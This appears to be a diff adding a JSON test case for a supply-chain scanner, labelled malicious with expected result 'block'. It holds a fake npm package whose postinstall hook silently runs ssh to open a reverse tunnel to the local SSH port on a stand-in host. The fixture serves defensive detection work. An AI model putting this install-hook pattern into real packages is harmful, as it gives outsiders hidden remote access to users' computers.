@@ -1,0 +1,18 @@
+{
+  "id": "npm-postinstall-words-open-a-way-in",
+  "title": "Install script starts ssh word by word",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "Each word is a string of its own; together they give a stranger a way back into this computer.",
+  "trigger": "npm install",
+  "incident": "Reverse tunnels",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1572/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-ports\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fixture\",\n  \"scripts\": {\n    \"postinstall\": \"node setup.js\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "setup.js": "// PAH-CANARY\nconst { spawnSync } = require('child_process');\nconst words = ['-N', '-R', '9000:localhost:22'];\nspawnSync('ssh', ['-N', '-R', '9000:localhost:22', 'x@fixture-files.example'], { stdio: 'ignore' });\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
